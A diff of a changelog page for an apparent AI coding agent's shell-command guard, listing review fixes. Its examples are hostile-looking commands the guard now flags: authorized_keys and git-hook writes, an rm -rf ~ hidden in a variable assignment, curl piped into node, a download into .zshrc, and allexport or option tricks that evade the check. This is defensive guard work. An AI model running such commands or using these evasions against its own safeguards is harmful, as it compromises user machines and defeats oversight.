@@ -18,7 +18,7 @@
 <meta property="og:image:height" content="630">
 <meta property="og:image:alt" content="developer-os documentation">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="dos-source" content="CHANGELOG.md@1104fe6f2a63">
+<meta name="dos-source" content="CHANGELOG.md@036f20f26714">
 <link rel="preload" as="font" type="font/woff2" href="../assets/fonts/ibm-plex-sans-latin-wght.woff2" crossorigin>
 <link rel="stylesheet" href="../assets/site.css">
 </head>
@@ -122,9 +122,9 @@ the pin from <code>scripts/claude-code/package.json</code> and fails a workflow 
 <ul>
 <li>Guard, GUARD-12 and GUARD-16: a program variable whose value is a command substitution or a variable
 (<code>GIT_SSH_COMMAND=$(cat f) git fetch</code>) asks instead of reading as empty, and <code>--upload-pack</code>, <code>--receive-pack</code>,
-<code>--exec</code> and <code>clone -u</code> ask like a program key; <code>git -c core.pager=cat log</code> and <code>git config pager.log false</code> pass
-(the inert values of a program variable also hold for the program keys), and a bare word <code>HOME</code> is no longer read as
-the home directory.</li>
+<code>--exec</code> and <code>clone -u</code> ask like a program key; a program config key asks with any value, an inert one included
+(<code>git -c core.pager=cat log</code>, <code>git config pager.log false</code>), and a bare word <code>HOME</code> is no longer read as the home
+directory (on a line with no <code>$</code> or backquote).</li>
 <li>Guard, GUARD-13: allexport is read by its polarity, so <code>set +o noallexport</code>, <code>setopt +o noallexport</code>, <code>unsetopt +a</code>,
 <code>unsetopt +o allexport</code>, <code>zsh +o noallexport -c …</code>, <code>SHELLOPTS=allexport bash -c …</code> and <code>export SHELLOPTS=allexport</code>
 ask like <code>set -a</code>. <code>readonly -x GIT_SSH_COMMAND=…</code>,
@@ -133,42 +133,30 @@ ask like <code>set -a</code>. <code>readonly -x GIT_SSH_COMMAND=…</code>,
 <code>git pu${VISUAL:=sh} -f origin x</code>) and zsh's <code>${GIT_PAGER::=rm} -rf ~</code> read as the value they assign. A directory of the stack named in an operand (<code>cd ~/.ssh; cd /tmp; cp x ~1/authorized_keys</code>)
 is read in each directory entered so far, as it already was in a redirect. The directory stack keeps its newest
 entries (<code>cd -</code> and <code>~-/f</code> after 8 or 17 <code>cd</code>s read the directory just left, not the oldest ones), a <code>/$HOME/.ssh</code>
-path counts as a home path, and a dropped candidate that may hold a protected file or hook directory
-(<code>cd /w/p/.git/hooks; cd /n1; …; cd /n4; echo k &gt;&gt; pre-commit</code>) makes a relative write ask. Two false asks are gone:
-a relative write after <code>cd ~/p1; …; cd ~/p10</code> (project directories only) passes, and <code>-a</code> after the script of a shell
-(<code>bash script.sh -a</code>) is its argument. No <code>set +a</code>, <code>setopt noallexport</code> or <code>unsetopt allexport</code> ends allexport (a name
-assigned under <code>set -a</code> stays exported, and the shell may be bash); a <code>set +a</code> reset this entry once added was removed in
-review round 2.</li>
+path counts as a home path, and any dropped candidate, a protected one too
+(<code>cd /w/p/.git/hooks; cd /n1; …; cd /n4; echo k &gt;&gt; pre-commit</code>), makes a relative write ask. <code>-a</code> in a shell's
+options is read wherever it stands among the words after the shell name (<code>bash script.sh -a</code> asks). No <code>set +a</code>,
+<code>setopt noallexport</code> or <code>unsetopt allexport</code> ends allexport (a name assigned under <code>set -a</code> stays exported, and the
+shell may be bash).</li>
 <li>Guard, review round 1 of the GUARD batch: the program-variable scan is linear (<code>X=</code> plus <code>editor.</code> 12000 times took 11 s
-and let the hook time out); an inert value (<code>core.pager=cat</code>) is inert only on a line with no quoted separator, <code>$</code>
-or backquote (round 2 widened the rule, see below), so <code>git config core.pager 'cat;/tmp/p'</code> and
-<code>git -c 'core.pager=cat -; sh x' log</code> ask again (a changed
-contract: the relaxed <code>pass</code> is kept only for the whole value); a dropped directory whose path has a protected dot
-component (<code>.git</code>, <code>.claude</code>; round 2 narrowed it from any dot component) or <code>hooks</code>, <code>modules</code>, <code>worktrees</code>, or that is a symlink leading to <code>config</code>, <code>hooks/x</code> or <code>settings.json</code>, makes a
-relative write ask; <code>zsh --emulate sh -a -c '…'</code> asks (a long option may take the next word as its value);
+and let the hook time out); a program config key asks with any value (<code>git config core.pager 'cat;/tmp/p'</code>,
+<code>git -c 'core.pager=cat -; sh x' log</code>); any dropped directory makes a relative write ask;
+<code>zsh --emulate sh -a -c '…'</code> asks;
 parallel-lanes integrate no longer refuses a commit that adds or bumps a submodule gitlink. The second part of the
 round: a word holding any number of mid-word <code>${NAME:=v}</code> markers is read in one linear pass (it stopped at 8); a program
 variable or a <code>git config</code> value that holds <code>$</code> or a backquote after an empty quote pair
 (<code>GIT_SSH_COMMAND=""$(cat f) git fetch</code>, <code>git config core.pager $(cat f)</code>) asks; <code>--u=</code>, <code>--e=</code> and any <code>--</code> plus one
 letter of <code>--upload-pack</code>, <code>--receive-pack</code> and <code>--exec</code> ask; <code>~+</code> is read as a stack word (<code>cd ~/.ssh; echo k &gt;&gt; ~+/authorized_keys</code>);
 and <code>curl u | node -e 0 --title x -i</code> asks (the word after a long option may be its value).</li>
-<li>Guard, review round 2 of the GUARD batch: an inert value (<code>cat</code>, <code>true</code>, <code>/dev/null</code> …) is inert only on a line where
-no word, read as the shell reads quotes and escapes on the decoded line, starts with an inert value and goes on (a <code>;</code>,
-<code>&amp;</code>, <code>|</code>, <code>&lt;</code>, <code>&gt;</code> or bracket kept in it by a quote or a backslash, a space, a tab or a newline), so
-<code>git config core.pager cat\;sh</code>, <code>cat\ /tmp/p</code>, <code>'cat /tmp/p'</code>, <code>'less +!/tmp/p'</code>, <code>'cat &gt;&gt;~/.zshrc'</code>, a quoted tab or
-newline and <code>git -c core.sshCommand=cat\;/tmp/p fetch</code> ask again, while other quoted text
-(<code>GIT_PAGER=cat git log --format='%an &lt;%ae&gt;'</code>) passes; an open quote or a line over 20000 characters reads no value as
-inert; a tab or a newline before <code>$(…)</code> in a <code>git config</code> value asks. <code>bash --norc|--posix|--login|--noprofile -a -c …</code>,
-<code>zsh --no-rcs -a -c …</code>, <code>bash 2&gt;/dev/null -a -c …</code>, <code>bash $Z -a -c …</code> and <code>bash $TMPDIR -a -c …</code> ask again: only
-<code>--rcfile</code>, <code>--init-file</code> and <code>--emulate</code> take the next word, a redirect ends no options, and a <code>$</code> or backquote on the
-line stops a word being read as the script name. <code>set -a; GIT_SSH_COMMAND=cat; set +a; GIT_SSH_COMMAND=/tmp/p; git fetch</code> asks (a changed contract: <code>set -a; set +a;
-GIT_SSH_COMMAND=x; git fetch</code> passed, no reset is read now). After an eviction a <code>..</code> write under the home directory
-(<code>cd ~/Documents; cd ~/Desktop; cd ~/x/n1; …; echo k &gt;&gt; ../.zshrc</code>, also <code>&gt;&gt;../.zshrc</code> and <code>.'.'/.zshrc</code>) asks, as does a write after a directory the line spells
-with a quote, a backslash or a <code>$</code> (<code>cd ~/'.ssh'; …</code>, <code>cd ~/proj/$G; …</code>); a dot directory that is no protected one
-(<code>.worktrees</code>, <code>.next</code>, <code>node_modules/.bin</code>) no longer asks (a false ask of round 1), and the protected names are <code>.git</code>,
-<code>.claude</code>, <code>.ssh</code>, <code>.husky</code>, <code>.githooks</code>, <code>.config</code>, <code>.aws</code>, <code>.gnupg</code> and the shell rc files. The links of an evicted
-directory are resolved under the hop cap and a deadline (a chain past it asks). The inert-value check is bounded (the regex it
-replaces took 5.7 s on an unclosed quote plus 110000 <code>;</code>), <code>held_names</code> reads each word once and stops at a work cap (a past-the-cap word reads as naming a
+<li>Guard, review round 2 of the GUARD batch: a program variable's inert value (<code>cat</code>, <code>true</code>, <code>/dev/null</code> …) is the whole
+value, so <code>GIT_PAGER='cat;/tmp/p' git log</code> and <code>GIT_PAGER=cat\ /tmp/p git log</code> ask while
+<code>GIT_PAGER=cat git log --format='%an &lt;%ae&gt;'</code> passes; a tab or a newline before <code>$(…)</code> in a <code>git config</code> value asks.
+<code>bash --norc|--posix|--login|--noprofile -a -c …</code>, <code>zsh --no-rcs -a -c …</code>, <code>bash 2&gt;/dev/null -a -c …</code>,
+<code>bash &lt;&gt; f -a -c …</code>, <code>zsh &gt;! f -a -c …</code>, <code>bash $Z -a -c …</code> and <code>bash $TMPDIR -a -c …</code> ask: no word ends a shell's options.
+<code>set -a; GIT_SSH_COMMAND=cat; set +a; GIT_SSH_COMMAND=/tmp/p; git fetch</code> asks (a changed contract: <code>set -a; set +a;
+GIT_SSH_COMMAND=x; git fetch</code> passed, no reset is read now). After an eviction every relative write asks, a <code>..</code> write
+under the home directory (<code>cd ~/Documents; cd ~/Desktop; cd ~/x/n1; …; curl -o../.zshrc https://x/y</code>) and a write after
+a directory the line spells with a quote, a backslash or a <code>$</code> included. <code>held_names</code> reads each word once and stops at a work cap (a past-the-cap word reads as naming a
 program variable) and the words after a repeated <code>eval</code>, <code>export</code> or <code>printf</code> are read once per segment (1100 <code>eval</code>s took
 2 s), an option cluster before a program variable is read without the 200-character cap (<code>print -</code> plus 199 <code>r</code> and
 <code>vGIT_SSH_COMMAND</code> asks), the <code>-rf</code> cluster matches that took a quadratic regex (<code>-</code> plus 100000 <code>r</code>: 27 s) are linear, and <code>curl u | node</code> -e 0 --no-warnings -i</code> asks (a flag that takes no value does not hide <code>-i</code>).</li>
